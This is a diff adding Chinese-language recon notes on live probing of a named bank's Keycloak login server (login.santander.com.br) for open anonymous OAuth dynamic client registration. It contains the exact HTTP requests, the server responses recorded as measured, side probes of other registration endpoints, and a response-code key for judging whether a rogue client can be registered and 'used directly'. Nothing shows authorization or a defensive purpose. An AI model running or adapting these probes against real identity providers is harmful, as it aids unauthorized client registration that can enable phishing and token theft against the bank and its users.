@@ -1,0 +1,51 @@
+### 环境（实测）
+# IdP: https://login.santander.com.br （Keycloak，/auth 前缀，realm=corp，前置 Akamai）
+# 结论：匿名 DCR 认证通道开启（未强制 initial access token），唯一阻断 = realm 级策略
+#       "Max Clients Limit"，realm 已有 200 个 client。
+
+### 步骤 1 —— 匿名合法元数据（定性）
+POST /auth/realms/corp/clients-registrations/openid-connect HTTP/2
+Host: login.santander.com.br
+Content-Type: application/json
+
+{"client_name":"probe-x1","redirect_uris":["https://example.com/cb"],"grant_types":["authorization_code"],"response_types":["code"],"token_endpoint_auth_method":"none"}
+
+# 实测回显：
+# HTTP/2 403
+# {"error":"insufficient_scope",
+#  "error_description":"Policy 'Max Clients Limit' rejected request to client-registration service. Details: It's allowed to have max 200 clients per realm"}
+
+### 步骤 2 —— 畸形元数据证明已进入反序列化（关键证据，证明未被鉴权拦截）
+POST /auth/realms/corp/clients-registrations/openid-connect HTTP/2
+Host: login.santander.com.br
+Content-Type: application/json
+
+{"bogus_field":"x"}
+
+# 实测回显：
+# HTTP/2 400
+# {"error":"Unrecognized field \"bogus_field\" (class org.keycloak.representations.oidc.OIDCClientRepresentation), not marked as ignorable ..."}
+
+### 步骤 3 —— 对照：主动给坏 token 才验签
+POST /auth/realms/corp/clients-registrations/openid-connect HTTP/2
+Host: login.santander.com.br
+Authorization: Bearer garbage123
+Content-Type: application/json
+
+{"redirect_uris":["https://example.com/cb"],"grant_types":["authorization_code"],"response_types":["code"]}
+
+# 实测回显：
+# HTTP/2 401
+# {"error":"invalid_token","error_description":"Failed decode token"}
+
+### 旁证（各一次）
+# POST /auth/realms/corp/clients-registrations/default          -> 403 同上 Max Clients Limit
+# 同端点 + 已存在 client_id                                     -> 400 "Client Identifier included"
+# POST /auth/realms/corp/clients-registrations/saml2-entity-descriptor -> 500 unknown_error（不作判据）
+
+### 判据速记
+# 201/203 + client_id/client_secret ......... 注册成功（配额有槽），可直接用
+# 403 + "Max Clients Limit" ................. 通道开、realm 满额（本条命中）
+# 400 + Unrecognized field (...) ............ 已进入反序列化，鉴权层未拦截
+# 401 + invalid_token（匿名态） ............. 该 realm 强制 Initial Access Token
+# 401 + invalid_token（仅在带 token 时） .... 对照成功，说明只验主动提供的 token
